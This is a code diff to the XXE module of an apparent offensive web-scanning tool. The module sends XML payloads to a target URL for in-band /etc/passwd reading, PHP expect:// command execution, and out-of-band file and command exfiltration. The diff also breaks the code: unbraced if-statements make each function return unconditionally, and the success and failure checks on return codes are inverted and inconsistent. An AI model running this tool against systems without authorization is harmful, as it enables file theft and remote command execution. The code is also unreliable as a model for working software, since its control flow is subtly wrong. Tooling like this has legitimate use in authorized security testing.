@@ -27,10 +27,11 @@ static int send_payload(const char *target_url, const char *payload_name,
     snprintf(results, sizeof(results), "%s/xxe_results.txt", output_dir);
 
     request r = {0};
-    int rc = http_send_xml(&r, target_url, path);      /* raw application/xml */
+    int rc = http_send_post(&r, target_url, true, path, false, NULL);      /* raw application/xml */
     if (rc == 0)
-        rc = http_send_post(&r, target_url, true, path, false, NULL); /* fallback */
-
+        fprintf(stderr, "[xxe] failed to send XML payload to %s\n", target_url);
+        return 1;
+        
     int verdict = 0;
     if (rc != 0) {
         verdict = -1;
@@ -64,9 +65,10 @@ static int check_xml(char *target_url) {
         return 1;
 
     request r = {0};
-    int rc = http_send_xml(&r, target_url, path);
+    int rc = http_send_post(&r, target_url, true, path, false, NULL);
     if (rc == 0)
-        rc = http_send_post(&r, target_url, true, path, false, NULL);
+        fprintf(stderr, "[xxe] failed to send XML payload to %s\n", target_url);
+        return 1;
 
     int verdict;
     if (rc == 0)            verdict = -1;                 /* transport failure */
@@ -94,10 +96,10 @@ int xxe(char *target_url, char *output_dir) {
 
     int hits = 0;
     static const char *payloads[] = {
-        "file.xml",           /* in-band /etc/passwd              */
-        "command.xml",        /* expect:// exec (PHP)             */
-        "exfil_file.xml",     /* OOB file exfil                   */
-        "exfil_command.xml",  /* OOB exec exfil                   */
+        "glassworm/XXE/file.xml",           /* in-band /etc/passwd              */
+        "glassworm/XXE/command.xml",        /* expect:// exec (PHP)             */
+        "glassworm/XXE/exfil_file.xml",     /* OOB file exfil                   */
+        "glassworm/XXE/exfil_command.xml",  /* OOB exec exfil                   */
     };
     for (size_t i = 0; i < sizeof(payloads)/sizeof(payloads[0]); i++) {
         int v = send_payload(target_url, payloads[i], output_dir);
@@ -112,11 +114,11 @@ int xxe(char *target_url, char *output_dir) {
                "collaborator callback — check your OOB inbox).\n");
 
     /* OOB probe with external DTD (blind XXE) — only when XML was accepted */
-    if (resolve_payload("request.xml", (char[buf_xxlarge]){0}, 2048)) {
+    if (resolve_payload("glassworm/XXE/request.xml", (char[buf_xxlarge]){0}, 2048)) {
         request r = {0};
         char path[buf_xxlarge];
-        resolve_payload("request.xml", path, sizeof(path));
-        if (http_send_xml(&r, target_url, path) == 0)
+        resolve_payload("glassworm/XXE/request.xml", path, sizeof(path));
+        if (http_send_post(&r, target_url, true, path, false, NULL) != 0)
             printf("[xxe] OOB probe sent (%s) — check collaborator\n", path);
         request_free(&r);
     }
